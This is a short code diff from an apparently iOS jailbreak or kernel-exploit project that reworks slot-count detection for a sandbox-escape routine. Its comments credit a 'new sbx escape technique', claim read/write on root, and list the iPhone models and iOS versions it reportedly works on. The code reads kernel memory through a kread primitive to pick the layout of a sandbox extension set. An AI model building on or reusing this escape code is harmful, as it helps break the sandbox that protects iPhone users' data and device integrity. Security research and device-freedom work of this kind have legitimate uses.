@@ -29,9 +29,13 @@
 // Kudos to CrazyMind90 for revealing new sbx escape technique!
 // This is almost same behavior with sandbox_extension_consume with r/w on root
 // Confirmed works on iPhone 14 Pro/17.2.1, iPhone SE3/26.0
-#define EXT_SET_SLOTS_MAX 16
-#define EXT_SET_SLOTS_MIN 9
-static int gExtSetSlotCount = EXT_SET_SLOTS_MIN;
+// Baseline 9 is the safe layout for the 17-26 matrix (18.6 is a 128-byte
+// object with nine type buckets). Some 15/16/18.3 builds use sixteen; probe
+// slots 9-15 for a real class node instead of selecting by OS version alone
+// (18.3 is 16-slot, 18.6 is 9-slot, so a version table is not universal).
+#define EXT_SET_SLOTS_BASELINE 9
+#define EXT_SET_SLOTS_WIDE 16
+static int gExtSetSlotCount = EXT_SET_SLOTS_BASELINE;
 
 // fix7 (2026-12-06 run): the sandbox escape is rebuilt on lara/FFKRW's
 // device-proven 16.6 mechanics (tosoonmulu123-ui/DSPloit lara/kexploit/pe/sbx.m
@@ -94,13 +98,13 @@ static int ext_set_slot_count(uint64_t ext_set) {
     if (!ext_set || !is_kaddr_valid(ext_set))
         return gExtSetSlotCount;
 
-    for (int i = EXT_SET_SLOTS_MIN; i < EXT_SET_SLOTS_MAX; i++) {
+    for (int i = EXT_SET_SLOTS_BASELINE; i < EXT_SET_SLOTS_WIDE; i++) {
         if (sandbox_node_is_class(kread_ptr(ext_set + 8 * i))) {
-            gExtSetSlotCount = EXT_SET_SLOTS_MAX;
+            gExtSetSlotCount = EXT_SET_SLOTS_WIDE;
             return gExtSetSlotCount;
         }
     }
-    gExtSetSlotCount = EXT_SET_SLOTS_MIN;
+    gExtSetSlotCount = EXT_SET_SLOTS_BASELINE;
     return gExtSetSlotCount;
 }
 
